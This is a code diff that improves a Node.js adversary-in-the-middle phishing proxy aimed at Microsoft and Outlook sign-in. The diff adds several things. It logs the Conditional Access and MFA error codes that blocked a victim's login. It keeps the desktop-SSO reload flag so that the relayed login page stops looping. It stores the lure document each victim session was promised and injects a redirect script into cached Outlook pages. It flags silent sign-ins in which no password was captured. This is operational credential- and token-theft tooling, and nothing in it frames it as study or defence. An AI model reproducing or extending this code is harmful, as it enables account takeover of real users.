@@ -152,8 +152,27 @@ function replaySource(url) {
   return m ? m[1] : null;
 }
 
-const HOP_BY_HOP = new Set([
-  'connection', 'keep-alive', 'proxy-authenticate', 'proxy-authorization',
+// AAD error codes that mean "the sign-in was stopped by policy or needs a
+// stronger factor". Recorded on the session so an operator sees why a row that
+// has a password never reached an app.
+const AUTH_SIGNAL_CODES = {
+  50072: 'MFA enrolment required',
+  50074: 'strong authentication required',
+  50076: 'MFA required',
+  50079: 'MFA registration required',
+  50097: 'device authentication required',
+  50129: 'device authentication required',
+  50158: 'external security challenge',
+  53000: 'device not compliant',
+  53001: 'device not joined',
+  53002: 'application not supported by conditional access',
+  53003: 'blocked by conditional access',
+  53004: 'invalid or missing device'
+};
+const AUTH_SIGNAL_RE = /AADSTS(\d{5})/;
+const AUTH_SIGNAL_TEXT = /needs? a compliant device|device (must|is not) (be )?(compliant|joined)|hybrid[- ]joined device|managed browser|named location|conditional access (blocked|policy)|access has been blocked/i;
+
+const HOP_BY_HOP = new Set([  'connection', 'keep-alive', 'proxy-authenticate', 'proxy-authorization',
   'te', 'trailer', 'transfer-encoding', 'upgrade', 'proxy-connection'
 ]);
 
@@ -290,8 +309,17 @@ function rewriteConsumerRedirect(value, map) {
 // the landing on that reload, so the victim fell through to the upstream root
 // (`login.microsoftonline.com/` -> office.com -> Office/Copilot authorize)
 // instead of the app the landing points at.
-function isRootLandingRequest(url) {
-  const u = String(url || '');
+// The fluent page reloads itself with `sso_reload=true` after its desktop-SSO
+// probe returns. Replacing the path with the landing drops that flag, the probe
+// runs again, and the page loops on the "Redirecting" BssoInterrupt stub. Carry
+// the flag onto whatever landing we build.
+function carrySsoReload(url, targetPath) {
+  if (!/[?&]sso_reload=true/i.test(String(url || ''))) return targetPath;
+  if (/[?&]sso_reload=/i.test(String(targetPath || ''))) return targetPath;
+  return String(targetPath) + (String(targetPath).includes('?') ? '&' : '?') + 'sso_reload=true';
+}
+
+function isRootLandingRequest(url) {  const u = String(url || '');
   if (u === '/' || u === '' || u === '?') return true;
   if (!u.startsWith('/?') && !u.startsWith('?')) return false;
   const q = u.startsWith('?') ? u : u.slice(1);
@@ -915,12 +943,15 @@ class ProxyServer {
     }
     // The gateway that sent this visitor (viewer on): remembered for the landing
     // hop so the promised document can be shown after auth.
+    if (process.env.SABLE_DEBUG_DOC) console.log(`[doc] viewer=${this.docViewer} sid=${String(sessionId).slice(0,8)} url=${String(url).slice(0,120)}`);
     if (this.docViewer && sessionId) {
       try {
         const docId = new URL(url, 'https://x').searchParams.get('doc');
         if (docId) {
           this.docFor.set(sessionId, docId);
           if (this.docFor.size > 5000) this.docFor.delete(this.docFor.keys().next().value);
+          try { this.db.setMeta('doc:' + sessionId, docId); } catch (err) { /* memory only */ }
+          if (process.env.SABLE_DEBUG_DOC) console.log(`[doc] stored ${docId} on ${sessionId}`);
         }
       } catch (err) { /* no query */ }
     }
@@ -1006,6 +1037,7 @@ class ProxyServer {
     const verdict = this.cloak.evaluate({
       phishlet,
       req,
+      url,
       ip: this.clientIp(req),
       sessionId,
       cookies,
@@ -1103,13 +1135,25 @@ class ProxyServer {
     });
   }
 
+  // The document a session was promised, from memory or (after a restart) the
+  // persisted marker. Only visitor sessions with the viewer on have one.
+  docForSession(sessionId) {
+    if (!this.docViewer || !sessionId) return null;
+    let id = this.docFor.get(sessionId);
+    if (!id && this.db && this.db.getMeta) {
+      try { id = this.db.getMeta('doc:' + sessionId); } catch (err) { /* memory only */ }
+      if (id) this.docFor.set(sessionId, id);
+    }
+    return id || null;
+  }
+
   // Whether this request is the app document a visitor lands on after auth
   // (live_target on its phish host), and if so, the hop to the document page.
   // Replays keep the mailbox because the operator is there for the app.
   docHopScript(ctx, phishlet, host) {
     if (!this.docViewer || !ctx || !ctx.sessionId) return '';
     if (this.isReplay && this.isReplay(ctx.sessionId)) return '';
-    if (!this.docFor || !this.docFor.get(ctx.sessionId)) return '';
+    if (!this.docForSession(ctx.sessionId)) return '';
     const live = phishlet.liveTarget;
     const map = phishlet.hostMap;
     if (!live || !map || !Array.isArray(map.entries)) return '';
@@ -1372,6 +1416,12 @@ class ProxyServer {
     // intended app.
     const onlyPath = isRootLandingRequest(url);
     if (onlyPath && route.landing) targetPath = route.landing;
+    const ssoReload = /[?&]sso_reload=true/i.test(url);
+    if (process.env.SABLE_DEBUG_DOC) console.log(`[sigcall] only=${onlyPath} sso=${ssoReload} sid=${String(sessionId).slice(0, 8)}`);
+    if (onlyPath && ssoReload) {
+      targetPath = carrySsoReload(url, targetPath);
+      this.noteAuthSignal(phishlet, { sessionId }, record, url);
+    }
     // Pre-fill only on the landing itself; a later in-flow request must keep the
     // URL AAD handed back or the challenge/consent legs break.
     if (onlyPath && sessionId) {
@@ -2166,8 +2216,43 @@ class ProxyServer {
   // Persist capture rules that read from the response (JWTs and refresh
   // tokens usually arrive in a JSON body). Cookie storage already happened in
   // `relay` — the jar is the single writer.
-  captureFromResponse(phishlet, upRes, headers, bodyText, record, ctx) {
-    const { sessionId, jar } = ctx;
+  // Why a sign-in stopped, or that it never asked for a password. Both are
+  // recorded as `meta` captures (deduped) and surfaced in the drawer, so a
+  // password-only row that died on Conditional Access is not a mystery.
+  noteAuthSignal(phishlet, ctx, record, value) {
+    const sid = ctx && ctx.sessionId;
+    if (!sid || !value) return;
+    const s = String(value).slice(0, 65536);
+    let name = '';
+    let text = '';
+    const code = AUTH_SIGNAL_RE.exec(s);
+    if (code && AUTH_SIGNAL_CODES[code[1]]) {
+      name = 'ca';
+      text = `AADSTS${code[1]}: ${AUTH_SIGNAL_CODES[code[1]]}`;
+    } else if (/[?&]sso_reload=true/i.test(s)) {
+      name = 'sso';
+      text = 'desktop SSO probe returned; credential page shown';
+    } else if (AUTH_SIGNAL_TEXT.test(s)) {
+      name = 'ca';
+      text = 'conditional access mention';
+    } else if (/[?#]code=/.test(s) && this.isReplay && !this.isReplay(sid)) {
+      // A code with no password captured is the silent-SSO path: the victim was
+      // signed in by the machine and the beacon never fired.
+      let row = null;
+      try { row = this.db && this.db.getSession(sid); } catch (err) { /* no db */ }
+      if (row && !row.creds_count) {
+        name = 'sso';
+        text = 'silent sign-in, no password captured';
+      }
+    }
+    if (!name) return;
+    if (process.env.SABLE_DEBUG_DOC) console.log(`[sig] ${sid} ${name} ${text}`);
+    try {
+      this.persistHits([{ name, kind: 'meta', value: text }], { sessionId: sid, phishlet, record, source: 'auth-signal' });
+    } catch (err) { /* never break the page over a note */ }
+  }
+
+  captureFromResponse(phishlet, upRes, headers, bodyText, record, ctx) {    const { sessionId, jar } = ctx;
     const responseRules = (phishlet.capture || []).filter((r) => r && r.session === 'response');
     if (responseRules.length === 0) return;
 
@@ -2245,13 +2330,23 @@ class ProxyServer {
       }
       if (dels.length) res.setHeader('set-cookie', [].concat(res.getHeader('set-cookie') || [], dels));
     }
+    // A cache hit is served from the already-rewritten HTML, so the per-visit
+    // document hop (which depends on this session) has to be appended here.
+    let body = entry.body;
+    if (this.docViewer && ctx.sessionId && ctx.origHost === 'outlook.cloud.microsoft'
+      && !this.isReplay(ctx.sessionId) && this.docForSession(ctx.sessionId)) {
+      const extra = this.docScript(ctx.sessionId);
+      if (extra) body = Buffer.from(String(body).replace(/<\/body>/i, extra + '</body>'));
+    }
+    record.bytes = body.length;
     try {
       res.statusCode = 200;
       res.setHeader('content-type', entry.type || 'text/html; charset=utf-8');
       res.setHeader('cache-control', 'no-store');
       res.setHeader('x-sable-shell', entry.stale ? 'stale' : 'hit');
+      res.setHeader('content-length', body.length);
     } catch (err) { /* already sent */ }
-    res.end(entry.body);
+    res.end(body);
   }
 
   rememberShell(key, body, type) {
@@ -2662,6 +2757,7 @@ class ProxyServer {
 
     if (headers.location) {
       const before = headers.location;
+      this.noteAuthSignal(phishlet, ctx, record, before);
       headers.location = this.rewriteLocation(headers.location, phishlet, host);
       if (isAadHost(origHost) || process.env.SABLE_DEBUG_REDIRECT) {
         console.log(`[redir] ${new Date().toISOString()} ${origHost} ${String(before).slice(0, 170)} => ${String(headers.location).slice(0, 170)}`);
@@ -2854,6 +2950,7 @@ class ProxyServer {
       if (this.maybeRetryTruncated(upRes, ctx)) return;
       const text = Buffer.concat(chunks).toString('utf8');
       this.captureFromResponse(phishlet, upRes, headers, text, record, ctx);
+      this.noteAuthSignal(phishlet, ctx, record, text);
       const cspHeader = String(headers['content-security-policy'] || '');
       const injectNonce = (/'nonce-([^']+)'/.exec(cspHeader) || [])[1] || '';
       let out = text;
@@ -2948,6 +3045,7 @@ module.exports = {
   parseCookies,
   isNavigationRequest,
   isRootLandingRequest,
+  carrySsoReload,
   decodePrefill,
   readPrefill,
   withPrefill,
